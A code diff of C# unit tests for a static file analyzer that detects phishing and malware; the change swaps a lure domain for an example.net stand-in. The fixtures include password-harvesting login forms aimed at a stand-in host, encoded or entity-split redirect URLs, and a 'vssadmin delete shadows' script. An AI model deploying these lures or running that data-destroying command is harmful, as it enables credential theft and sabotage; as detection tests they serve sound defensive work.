@@ -68,7 +68,7 @@ public sealed class StaticArtifactAnalyzerTests
     [Fact]
     public void DiskImage_IsReadWithItsLongNamesAndFolders()
     {
-        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray();
+        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.example.net/p'><input type=password></form></html>"u8.ToArray();
         var image = Iso(("Invoice December 2026.lnk", Noise(3000)), ("Über uns.html", page));
 
         var result = Analyze("scan.iso", image);
@@ -162,18 +162,18 @@ public sealed class StaticArtifactAnalyzerTests
         byte[] picture = [0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A, .. new byte[100]];
         var script = "vssadmin delete shadows /all"u8.ToArray();
 
-        var section = Section("\0Invoice.pdf.cmd\0See https://files.sign-in.cfd/a\0", Embedded(picture), Embedded(script));
+        var section = Section("\0Invoice.pdf.cmd\0See https://files.sign-in.example.net/a\0", Embedded(picture), Embedded(script));
         var result = Analyze("a.one", section);
         Assert.Equal(("OneNote Document", ThreatVerdict.Malicious), (result.DetectedFileType, result.Verdict));
         Assert.Contains(result.MatchedRules, r => r.RuleId == "NL-YARA-017");
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/a");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.example.net/a");
         Assert.Equal(["Invoice.pdf.cmd", "picture"], result.Attachments!.Select(a => a.FileName));
         Assert.Equal(Convert.ToHexStringLower(System.Security.Cryptography.SHA256.HashData(script)), result.Attachments![0].Sha256);
 
         // Windows allows nearly every character in a name
         Assert.All(["Invoice #12.js", "Ana's notes.hta", "\u8BF7\u6C42.library-ms", "a%1.scr"], name =>
             Assert.Contains(Analyze("a.one", Section($"\0{name}\0", Embedded(script))).MatchedRules, r => r.RuleId == "NL-YARA-017"));
-        Assert.Contains(Analyze("a.one", Section("\0HYPERLINK \"file://files.sign-in.cfd/a\"\0")).Findings, f => f.Contains("files.sign-in.cfd") && AnalysisGap.IsIn(f));
+        Assert.Contains(Analyze("a.one", Section("\0HYPERLINK \"file://files.sign-in.example.net/a\"\0")).Findings, f => f.Contains("files.sign-in.example.net") && AnalysisGap.IsIn(f));
         Assert.Equal(ThreatVerdict.Benign, Analyze("a.one", Section("\0anna@contoso.com\0www.contoso.com\0We use Node.js\0run.cmd\0")).Verdict);
         Assert.All(["scan@home.hta", "invoice.com"], name => Assert.Contains(Analyze("a.one", Section($"\0{name}\0", Embedded(script))).MatchedRules, r => r.RuleId == "NL-YARA-017"));
         Assert.Contains(Analyze("a.one", Section("\0anna@contoso.com\0scan@home.hta\0", Embedded(script))).MatchedRules, r => r.RuleId == "NL-YARA-017");
@@ -259,30 +259,30 @@ public sealed class StaticArtifactAnalyzerTests
     /// runs a script whatever it mentions.
     /// </summary>
     [Theory]
-    [InlineData("a.xml", "<!-- schemas.microsoft.com/office/word/2003/wordml --><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://collect.sign-in.cfd/p'><input type='password'/></form></html>")]
-    [InlineData("a.xml", "<?mso-application progid='Word.Document'?><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://collect.sign-in.cfd/p'><input type='password'/></form></html>")]
-    [InlineData("a.xml", "<x:html xmlns:x='http://www.w3.org/1999/xhtml'><x:form action='https://collect.sign-in.cfd/p'><x:input type='password'/></x:form></x:html>")]
-    [InlineData("a.xml", "<a xmlns:x='http://www.w3.org/1999/&#120;html'><x:form action='https://collect.sign-in.cfd/p'><x:input type='password'/></x:form></a>")]
-    [InlineData("a.xml", "<!DOCTYPE a [<!ENTITY n 'http://www.w3.org/1999/xhtml'><!ENTITY f \"&#60;x:input type='password'/>\">]><a xmlns:x='&n;'><x:form action='https://collect.sign-in.cfd/p'>&f;</x:form></a>")]
-    [InlineData("a.xml", "<w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><x:form xmlns:x='http://www.w3.org/1999/xhtml' action='https://collect.sign-in.cfd/p'><x:input type='password'/></x:form></w:wordDocument>")]
+    [InlineData("a.xml", "<!-- schemas.microsoft.com/office/word/2003/wordml --><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://collect.sign-in.example.net/p'><input type='password'/></form></html>")]
+    [InlineData("a.xml", "<?mso-application progid='Word.Document'?><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://collect.sign-in.example.net/p'><input type='password'/></form></html>")]
+    [InlineData("a.xml", "<x:html xmlns:x='http://www.w3.org/1999/xhtml'><x:form action='https://collect.sign-in.example.net/p'><x:input type='password'/></x:form></x:html>")]
+    [InlineData("a.xml", "<a xmlns:x='http://www.w3.org/1999/&#120;html'><x:form action='https://collect.sign-in.example.net/p'><x:input type='password'/></x:form></a>")]
+    [InlineData("a.xml", "<!DOCTYPE a [<!ENTITY n 'http://www.w3.org/1999/xhtml'><!ENTITY f \"&#60;x:input type='password'/>\">]><a xmlns:x='&n;'><x:form action='https://collect.sign-in.example.net/p'>&f;</x:form></a>")]
+    [InlineData("a.xml", "<w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><x:form xmlns:x='http://www.w3.org/1999/xhtml' action='https://collect.sign-in.example.net/p'><x:input type='password'/></x:form></w:wordDocument>")]
     public void PageInXml_IsReadAsAPage(string name, string content)
     {
         var result = Analyze(name, Encoding.ASCII.GetBytes($"<?xml version='1.0'?>{content}"));
 
         Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
-        Assert.Contains(result.Findings, f => f.Contains("collect.sign-in.cfd"));
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+        Assert.Contains(result.Findings, f => f.Contains("collect.sign-in.example.net"));
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.example.net/p");
     }
 
     [Theory]
-    [InlineData("a.wsf", "<job><script language='JScript'>/* schemas.microsoft.com/office/word/2003/wordml */ var u = 'aHR0cHM6Ly9maWxlcy5zaWduLWluLmNmZC9ydW4ucGhwP2lkPTQ3MTE=';</script></job>")]
-    [InlineData("a.svg", "<!DOCTYPE svg [<!ENTITY a 'https://files.sign'><!ENTITY b '-in.cfd/run.php?id=4711'>]><svg xmlns='http://www.w3.org/2000/svg'><s:script xmlns:s='http://www.w3.org/2000/svg'>location='&a;&b;'</s:script></svg>")]
+    [InlineData("a.wsf", "<job><script language='JScript'>/* schemas.microsoft.com/office/word/2003/wordml */ var u = 'aHR0cHM6Ly9maWxlcy5zaWduLWluLmV4YW1wbGUubmV0L3J1bi5waHA/aWQ9NDcxMQ==';</script></job>")]
+    [InlineData("a.svg", "<!DOCTYPE svg [<!ENTITY a 'https://files.sign'><!ENTITY b '-in.example.net/run.php?id=4711'>]><svg xmlns='http://www.w3.org/2000/svg'><s:script xmlns:s='http://www.w3.org/2000/svg'>location='&a;&b;'</s:script></svg>")]
     public void ScriptInXml_IsReadAsAScript(string name, string content)
     {
         var result = Analyze(name, Encoding.ASCII.GetBytes($"<?xml version='1.0'?>{content}"));
 
         Assert.NotEqual(ThreatVerdict.Benign, result.Verdict);
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/run.php?id=4711");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.example.net/run.php?id=4711");
     }
 
     /// <summary>Text on a page that shows code is no code.</summary>
@@ -309,16 +309,16 @@ public sealed class StaticArtifactAnalyzerTests
 
     /// <summary>A list in the document says what a part is, so a page can have the name of any other part.</summary>
     [Theory]
-    [InlineData("word/chunk.xml", "<html><p>Please <a href='https://files.sign-in.cfd/a'>sign in</a><br></html>")]
-    [InlineData("word/chunk.vml", "<!DOCTYPE html><!-- x --><html><p>Please <a href='https://files.sign-in.cfd/a'>sign in</a><br></html>")]
-    [InlineData("word/chunk.bin", "\r\n{\\rtf1{\\field{\\*\\fldinst HYPERLINK \"https://files.sign-in.cfd/a\"}{\\fldrslt here}}}")]
-    [InlineData("word/chunk.png", "MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=b\r\n\r\n--b\r\nContent-Type: text/html\r\n\r\n<a href='https://files.sign-in.cfd/a'>x</a>\r\n--b--")]
-    [InlineData("word/chunk", "<html><p>Please <a href='https://files.sign-in.cfd/a'>sign in</a><br></html>")]
+    [InlineData("word/chunk.xml", "<html><p>Please <a href='https://files.sign-in.example.net/a'>sign in</a><br></html>")]
+    [InlineData("word/chunk.vml", "<!DOCTYPE html><!-- x --><html><p>Please <a href='https://files.sign-in.example.net/a'>sign in</a><br></html>")]
+    [InlineData("word/chunk.bin", "\r\n{\\rtf1{\\field{\\*\\fldinst HYPERLINK \"https://files.sign-in.example.net/a\"}{\\fldrslt here}}}")]
+    [InlineData("word/chunk.png", "MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=b\r\n\r\n--b\r\nContent-Type: text/html\r\n\r\n<a href='https://files.sign-in.example.net/a'>x</a>\r\n--b--")]
+    [InlineData("word/chunk", "<html><p>Please <a href='https://files.sign-in.example.net/a'>sign in</a><br></html>")]
     public void PageThatADocumentTakesIn_IsRead(string part, string content)
     {
         var result = Analyze("a.docx", Office((part, Encoding.ASCII.GetBytes(content))));
 
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/a");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.example.net/a");
         Assert.Equal(Path.GetFileName(part), Assert.Single(result.Attachments!).FileName);
     }
 
@@ -477,7 +477,7 @@ public sealed class StaticArtifactAnalyzerTests
     {
         static byte[] Attribute(uint id, byte[] value) => [2, .. BitConverter.GetBytes(id), .. BitConverter.GetBytes(value.Length), .. value, 0, 0];
         var script = "vssadmin delete shadows /all /quiet"u8.ToArray();
-        byte[] rtf = [.. "{\\rtf1 https://body.sign-in.cfd/x}"u8];
+        byte[] rtf = [.. "{\\rtf1 https://body.sign-in.example.net/x}"u8];
         byte[] body = [.. BitConverter.GetBytes(rtf.Length + 12), .. BitConverter.GetBytes(rtf.Length), .. "MELA"u8, 0, 0, 0, 0, .. rtf];
         byte[] file = [0x78, 0x9F, 0x3E, 0x22, 1, 0, .. Attribute(0x00069003, body), .. Attribute(0x00069002, new byte[14]), .. Attribute(0x00018010, "run.ps1\0"u8.ToArray()), .. Attribute(0x0006800F, script),
             .. Attribute(0x00069002, new byte[14]), .. Attribute(0x0006800F, "hello"u8.ToArray())];
@@ -486,11 +486,11 @@ public sealed class StaticArtifactAnalyzerTests
 
         Assert.Equal(["message.rtf", "run.ps1", "unnamed-attachment"], result.Attachments!.Select(a => a.FileName).Order(StringComparer.Ordinal));
         Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://body.sign-in.cfd/x");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://body.sign-in.example.net/x");
         Assert.Contains(Analyze("winmail.dat", file[..^4]).Findings, AnalysisGap.IsIn);
 
         // A text that was made from a page is that page
-        byte[] page = [.. "{\\rtf1\\ansi\\fromhtml1 {\\*\\htmltag <form action='https://collect.sign-in.cfd/p'><input type=password>}}"u8];
+        byte[] page = [.. "{\\rtf1\\ansi\\fromhtml1 {\\*\\htmltag <form action='https://collect.sign-in.example.net/p'><input type=password>}}"u8];
         byte[] html = [.. BitConverter.GetBytes(page.Length + 12), .. BitConverter.GetBytes(page.Length), .. "MELA"u8, 0, 0, 0, 0, .. page];
         var formatted = Analyze("winmail.dat", [0x78, 0x9F, 0x3E, 0x22, 1, 0, .. Attribute(0x00069003, html)]);
         Assert.Equal(("message.html", ThreatVerdict.Suspicious), (Assert.Single(formatted.Attachments!).FileName, formatted.Verdict));
@@ -578,18 +578,18 @@ public sealed class StaticArtifactAnalyzerTests
     [Fact]
     public void LinksInsideOfficeDocuments_BecomeIndicators()
     {
-        var result = Analyze("lure.docx", Office(("word/_rels/document.xml.rels", Relationship(HyperlinkType, "https://sign-in.cfd/m365"))));
+        var result = Analyze("lure.docx", Office(("word/_rels/document.xml.rels", Relationship(HyperlinkType, "https://sign-in.example.net/m365"))));
 
-        Assert.Contains(result.CarvedIocs, i => i.Type == IocType.Url && i.Value == "https://sign-in.cfd/m365");
+        Assert.Contains(result.CarvedIocs, i => i.Type == IocType.Url && i.Value == "https://sign-in.example.net/m365");
     }
 
     public static TheoryData<string, byte[]> LinksInDocumentBodies => new()
     {
-        { "word/document2.xml", Word("<w:r><w:fldChar w:fldCharType='begin'/></w:r><w:r><w:instrText>HYPER</w:instrText></w:r><w:r><w:instrText>LINK \"https://sign-in.cfd/m365?a=1&amp;b=2\"</w:instrText></w:r><w:r><w:fldChar w:fldCharType='end'/></w:r>") },
-        { "word/header1.xml", Word("<w:fldSimple w:instr=' HYPERLINK &quot;https://sign-in.cfd/m365?a=1&amp;b=2&quot; '/>") },
-        { "word/footnotes.xml", Word("<w:r><w:t>Copy https://sign-in.</w:t></w:r><w:r><w:t>cfd/m365?a=1&amp;b=2 to your browser</w:t></w:r>") },
-        { "xl/worksheets/sheet1.xml", "<worksheet><c><f>HYPERLINK(&quot;https://sign-in.cfd/m365?a=1&amp;b=2&quot;,&quot;Open&quot;)</f><v>Open</v></c></worksheet>"u8.ToArray() },
-        { "xl/connections.xml", "<connections><connection><webPr url='https://sign-in.cfd/m365?a=1&amp;b=2'/></connection></connections>"u8.ToArray() }
+        { "word/document2.xml", Word("<w:r><w:fldChar w:fldCharType='begin'/></w:r><w:r><w:instrText>HYPER</w:instrText></w:r><w:r><w:instrText>LINK \"https://sign-in.example.net/m365?a=1&amp;b=2\"</w:instrText></w:r><w:r><w:fldChar w:fldCharType='end'/></w:r>") },
+        { "word/header1.xml", Word("<w:fldSimple w:instr=' HYPERLINK &quot;https://sign-in.example.net/m365?a=1&amp;b=2&quot; '/>") },
+        { "word/footnotes.xml", Word("<w:r><w:t>Copy https://sign-in.</w:t></w:r><w:r><w:t>example.net/m365?a=1&amp;b=2 to your browser</w:t></w:r>") },
+        { "xl/worksheets/sheet1.xml", "<worksheet><c><f>HYPERLINK(&quot;https://sign-in.example.net/m365?a=1&amp;b=2&quot;,&quot;Open&quot;)</f><v>Open</v></c></worksheet>"u8.ToArray() },
+        { "xl/connections.xml", "<connections><connection><webPr url='https://sign-in.example.net/m365?a=1&amp;b=2'/></connection></connections>"u8.ToArray() }
     };
 
     [Theory]
@@ -598,7 +598,7 @@ public sealed class StaticArtifactAnalyzerTests
     {
         var result = Analyze("lure.docx", Office((part, content)));
 
-        Assert.Contains(result.CarvedIocs, i => i.Type == IocType.Url && i.Value == "https://sign-in.cfd/m365?a=1&b=2");
+        Assert.Contains(result.CarvedIocs, i => i.Type == IocType.Url && i.Value == "https://sign-in.example.net/m365?a=1&b=2");
         Assert.DoesNotContain(result.CarvedIocs, i => i.Value.Contains("openxmlformats", StringComparison.Ordinal));
         Assert.DoesNotContain(result.Findings, f => f.Contains("may have been missed"));
     }
@@ -606,27 +606,27 @@ public sealed class StaticArtifactAnalyzerTests
     [Fact]
     public void OpenDocumentLinks_BecomeIndicators()
     {
-        var body = "<office xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"https://sign-in.cfd/odf\">Open</a></office>"u8.ToArray();
+        var body = "<office xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"https://sign-in.example.net/odf\">Open</a></office>"u8.ToArray();
 
-        Assert.Contains(Analyze("a.odt", Zip(("content.xml", body))).CarvedIocs, i => i.Value == "https://sign-in.cfd/odf");
+        Assert.Contains(Analyze("a.odt", Zip(("content.xml", body))).CarvedIocs, i => i.Value == "https://sign-in.example.net/odf");
     }
 
     [Fact]
     public void DocumentThatIsTooLong_SaysSoAndKeepsWhatWasFound()
     {
-        var link = Word("<w:r><w:t>https://sign-in.cfd/first</w:t></w:r>");
+        var link = Word("<w:r><w:t>https://sign-in.example.net/first</w:t></w:r>");
         var padding = Encoding.ASCII.GetBytes($"<w>{new string(' ', 20_000_000)}</w>");
 
         var result = Analyze("a.docx", Office(("word/a.xml", link), ("word/b.xml", padding)));
 
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://sign-in.cfd/first");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://sign-in.example.net/first");
         Assert.Contains(result.Findings, f => f.Contains("may have been missed"));
     }
 
     [Fact]
     public void FilesInArchives_AreAnalysedLikeAttachments()
     {
-        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray();
+        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.example.net/p'><input type=password></form></html>"u8.ToArray();
         var zip = Zip(("logo.png", [0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A, .. Noise(500)]), ("docs/Invoice.html", page));
 
         foreach (var (name, content) in new (string, byte[])[]
@@ -642,14 +642,14 @@ public sealed class StaticArtifactAnalyzerTests
             Assert.Equal(Convert.ToHexStringLower(System.Security.Cryptography.SHA256.HashData(page)), file.Sha256);
             Assert.NotNull(file.ContainedIn);
             Assert.DoesNotContain(AttackTechniqueMapper.Map([], [.. result.WithAttachments()]), t => t.Id == "T1566.001");
-            Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+            Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.example.net/p");
         }
     }
 
     [Fact]
     public void DamagedOrProtectedFiles_DoNotHideTheOthers_AndAreMentioned()
     {
-        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray();
+        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.example.net/p'><input type=password></form></html>"u8.ToArray();
 
         // An unknown compression method in the first file, a wrong checksum, and a second archive behind the end of the first
         var zip = Zip(("first.txt", Noise(300)), ("Invoice.html", page));
@@ -675,7 +675,7 @@ public sealed class StaticArtifactAnalyzerTests
         Assert.Contains(Analyze("a.tar", shortcut).MatchedRules, r => r.RuleId == "NL-YARA-017");
 
         // An old format without a signature, whose first file has the name of a picture
-        var old = Tar("GIF89a.html", "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray());
+        var old = Tar("GIF89a.html", "<html><title>PayPal login</title><form action='https://collect.sign-in.example.net/p'><input type=password></form></html>"u8.ToArray());
         old.AsSpan(257, 8).Clear();
         "        "u8.CopyTo(old.AsSpan(148));
         Encoding.ASCII.GetBytes($"{Convert.ToString(old.Take(512).Sum(b => b), 8).PadLeft(6, '0')}\0 ").CopyTo(old, 148);
@@ -700,8 +700,8 @@ public sealed class StaticArtifactAnalyzerTests
         Assert.All(["word/media/image1.png", "word/media/oleObject1.bin"], name =>
             Assert.Contains(Analyze("a.docx", Office((name, ole))).WithAttachments(), r => r.FileName == Path.GetFileName(name) && r.Verdict != ThreatVerdict.Benign));
 
-        var withDocumentType = "<!DOCTYPE a><office xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"https://sign-in.cfd/odf\">Open</a></office>"u8.ToArray();
-        Assert.Contains(Analyze("a.odt", Zip(("content.xml", withDocumentType))).CarvedIocs, i => i.Value == "https://sign-in.cfd/odf");
+        var withDocumentType = "<!DOCTYPE a><office xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"https://sign-in.example.net/odf\">Open</a></office>"u8.ToArray();
+        Assert.Contains(Analyze("a.odt", Zip(("content.xml", withDocumentType))).CarvedIocs, i => i.Value == "https://sign-in.example.net/odf");
         Assert.Equal(ThreatVerdict.Unknown, Analyze("a.odt", Zip(("content.xml", "<a><b>"u8.ToArray()))).Verdict);
     }
 
@@ -731,18 +731,18 @@ public sealed class StaticArtifactAnalyzerTests
     public void ThousandsOfIndicators_AreLimited_WithoutLosingTheAddress()
     {
         static string Hashes(int file) => string.Join('\n', Enumerable.Range(0, 5000).Select(i => $"{file:x8}{i:x56}"));
-        var files = Enumerable.Range(0, 12).Select(i => ($"{i}.txt", Encoding.ASCII.GetBytes($"{Hashes(i)}\nhttps://real{i}.sign-in.cfd/p"))).ToArray();
+        var files = Enumerable.Range(0, 12).Select(i => ($"{i}.txt", Encoding.ASCII.GetBytes($"{Hashes(i)}\nhttps://real{i}.sign-in.example.net/p"))).ToArray();
 
         var single = Analyze("a.txt", files[0].Item2);
         Assert.Equal(IndicatorLimits.MaxPerType, single.CarvedIocs.Count(i => i.Type == IocType.Sha256));
-        Assert.Contains(single.CarvedIocs, i => i.Value == "https://real0.sign-in.cfd/p");
+        Assert.Contains(single.CarvedIocs, i => i.Value == "https://real0.sign-in.example.net/p");
         Assert.Equal(ThreatVerdict.Unknown, single.Verdict);
         Assert.Contains(single.Findings, f => f.Contains("more indicators than are kept"));
 
         var archive = Analyze("a.zip", Zip(files));
         Assert.Equal(IndicatorLimits.MaxPerType, archive.CarvedIocs.Count(i => i.Type == IocType.Sha256));
         Assert.InRange(archive.WithAttachments().Skip(1).Sum(a => a.CarvedIocs.Count), 1, IndicatorLimits.MaxPerUpload);
-        Assert.Contains(archive.CarvedIocs, i => i.Value == "https://real0.sign-in.cfd/p");
+        Assert.Contains(archive.CarvedIocs, i => i.Value == "https://real0.sign-in.example.net/p");
     }
 
     [Fact]
